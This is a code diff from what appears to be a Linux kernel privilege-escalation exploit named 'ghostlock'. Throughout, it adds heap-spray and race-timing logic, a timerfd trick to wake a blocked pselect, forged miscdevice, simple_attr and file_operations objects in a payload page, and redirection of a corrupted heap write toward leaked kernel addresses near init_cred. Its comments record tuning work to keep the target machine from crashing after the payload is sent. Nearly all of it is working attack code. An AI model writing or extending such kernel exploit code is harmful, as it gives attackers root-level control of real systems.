@@ -36,6 +36,55 @@ namespace {
 } // namespace
 
 namespace ghostlock::support {
+    /* The KDP stage's carrier page plan. Armed by the stage just before
+     * `prepare_good_kernel_page`; `prepare_skb_payload` writes the objects into
+     * the payload page and the stage disarms after the page is prepared. */
+    static CarrierPagePlan g_carrier_page;
+    static bool g_page_route_forced = false;
+    static bool g_prepared_page_armed = false;
+    static bool g_parked_walk_armed = false;
+
+    void arm_carrier_page(const CarrierPagePlan &plan) { g_carrier_page = plan; }
+
+    void disarm_carrier_page() { g_carrier_page = CarrierPagePlan{}; }
+
+    bool carrier_page_armed() { return g_carrier_page.active; }
+
+    void arm_page_route() { g_page_route_forced = true; }
+
+    void disarm_page_route() { g_page_route_forced = false; }
+
+    bool page_route_forced() { return g_page_route_forced; }
+
+    void arm_prepared_page() { g_prepared_page_armed = true; }
+
+    void disarm_prepared_page() { g_prepared_page_armed = false; }
+
+    bool prepared_page_armed() { return g_prepared_page_armed; }
+
+    void arm_parked_walk() { g_parked_walk_armed = true; }
+
+    void disarm_parked_walk() { g_parked_walk_armed = false; }
+
+    bool parked_walk_armed() { return g_parked_walk_armed; }
+
+    static int32_t g_route_wake_fd = -1;
+
+    void publish_route_wake_fd(int32_t fd) { g_route_wake_fd = fd; }
+
+    void route_wake_pselect() {
+        const int32_t fd = g_route_wake_fd;
+        if (fd < 0) {
+            return;
+        }
+        /* Arm the timerfd the route is blocked on: it becomes readable at the
+         * next tick, do_select sees a ready fd and the pselect returns. 1 ns
+         * is the minimum the timerfd accepts. */
+        struct itimerspec its{};
+        its.it_value.tv_nsec = 1;
+        (void) syscall(SYS_timerfd_settime, fd, 0, &its, nullptr);
+    }
+
     static const profile::kernel_offsets *profile_values(void) {
         return session::g_exploit_session.profile.values();
     }
@@ -552,6 +601,19 @@ namespace ghostlock::support {
             session::g_exploit_session.addresses.
             data_alias(session::g_exploit_session.addresses.init_cred_image_addr()),
             zero_value_override);
+        /* The KDP carrier insertion: the write's value is &C.list inside this
+         * page, an address that exists only now that `base` is leaked. The
+         * carrier plan is armed for exactly that write; the page fill below
+         * reads this same layout, so the page waiter and the route's stack
+         * stamp agree on the value, the target and the parent. */
+        if (g_carrier_page.active && request &&
+            request->mode == memory::WriteMode::Value && request->preserve_child) {
+            write_layout.right =
+                    base + static_cast<uintptr_t>(kCarrierCOff) +
+                    static_cast<uintptr_t>(g_carrier_page.miscdevice_list);
+            write_layout.left = request->target;
+            write_layout.parent = request->target - 8;
+        }
         (session::g_exploit_session.heap.current.fake_parent) = write_layout.parent;
         (session::g_exploit_session.heap.current.fake_right) = write_layout.right;
         (session::g_exploit_session.heap.current.fake_left) = write_layout.left;
@@ -742,6 +804,50 @@ namespace ghostlock::support {
             if (write_layout.needs_credential_copy &&
                 !fill_profile_cred_copy(p, tcp_layout ? kernel::TCP_CRED_COPY_OFF : kernel::CRED_COPY_OFF)) {
                 return 0;
+            }
+
+            /* The KDP stage's carrier page: controller C and data D (the
+             * miscdevice/simple_attr overlay), the fake file_operations and
+             * the read format. The buffer's page base sits at `p - delta`;
+             * the objects are at page 0x7000, clear of the route's fake
+             * lock/waiter/task in both payload layouts. The surrounding
+             * buffer fill is 0x41, so the carrier region is zeroed first
+             * (the simple_attr mutex must be the zeroed fast-path shape). */
+            if (g_carrier_page.active) {
+                const CarrierPagePlan &plan = g_carrier_page;
+                unsigned char *q = p - static_cast<std::ptrdiff_t>(payload_delta);
+                unsigned char *carrier = q + kCarrierPageOff;
+                memset(carrier, 0, 0x160);
+                memcpy(carrier, "%llx\n", 6);
+                put64(carrier, kCarrierFopsOff - kCarrierPageOff + plan.fops_owner, 0);
+                put64(carrier, kCarrierFopsOff - kCarrierPageOff + plan.fops_llseek,
+                      plan.llseek);
+                put64(carrier, kCarrierFopsOff - kCarrierPageOff + plan.fops_read,
+                      plan.read);
+                put64(carrier, kCarrierFopsOff - kCarrierPageOff + plan.fops_write,
+                      plan.write);
+                const uintptr_t c = base + kCarrierCOff;
+                const uintptr_t d = base + kCarrierDOff;
+                const uintptr_t fops = base + kCarrierFopsOff;
+                const uintptr_t fmt = base + kCarrierPageOff;
+                unsigned char *cp = carrier + (kCarrierCOff - kCarrierPageOff);
+                unsigned char *dp = carrier + (kCarrierDOff - kCarrierPageOff);
+                put32(cp, plan.miscdevice_minor, plan.minor);
+                put64(cp, plan.miscdevice_fops, fops);
+                put64(cp, plan.simple_attr_set, plan.set);
+                put64(cp, plan.miscdevice_list, d + plan.miscdevice_list);
+                /* DIAGNOSTIC (control 4): GhostSam's seed red line -- next
+                 * stays the second node, prev is 0. */
+                put64(cp, plan.miscdevice_list + 8, 0);
+                put64(cp, plan.simple_attr_data, c + plan.miscdevice_minor);
+                put64(cp, plan.simple_attr_fmt, fmt);
+                put32(dp, plan.miscdevice_minor, plan.minor);
+                put64(dp, plan.miscdevice_fops, fops);
+                put64(dp, plan.simple_attr_set, plan.set);
+                put64(dp, plan.miscdevice_list, plan.uinput_list);
+                put64(dp, plan.miscdevice_list + 8, 0); /* control 4 */
+                put64(dp, plan.simple_attr_data, c + plan.simple_attr_data);
+                put64(dp, plan.simple_attr_fmt, fmt);
             }
         }
         return 1;
@@ -1038,17 +1144,24 @@ namespace ghostlock::support {
         }
         pr_info("[spray] payload ready +%lldms\n", ms_since(&t_spray));
         snitch.reset();
+        pr_info("[spray] snitch context released +%lldms\n", ms_since(&t_spray));
 
-        for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
-            SYSCHK(close(prepare_ctx.memfds[i]));
-            prepare_ctx.memfds[i] = -1;
-            kill_child(prepare_ctx.childs[i]);
-        }
+        /* The 272 object-layer spray children are deliberately left parked
+         * here. Killing and reaping them in one burst right after the payload
+         * is sent is where every post-payload death landed (the periodic
+         * lines showed the loop progressing to child ~128/272 and then the box
+         * gone). They are pause() loops pinned to the main CPU with
+         * PR_SET_PDEATHSIG=SIGKILL, so they hold no state the write needs and
+         * they die with this process at the latest. Reap them in the
+         * background instead of in the critical window. */
+        pr_info("[spray] prepare children left parked (272) +%lldms\n",
+                ms_since(&t_spray));
 
         return base;
     }
 
     bool page_free_run(void) {
+        if (g_page_route_forced) return false;
         return route::page_free(session::g_exploit_session.profile);
     }
 
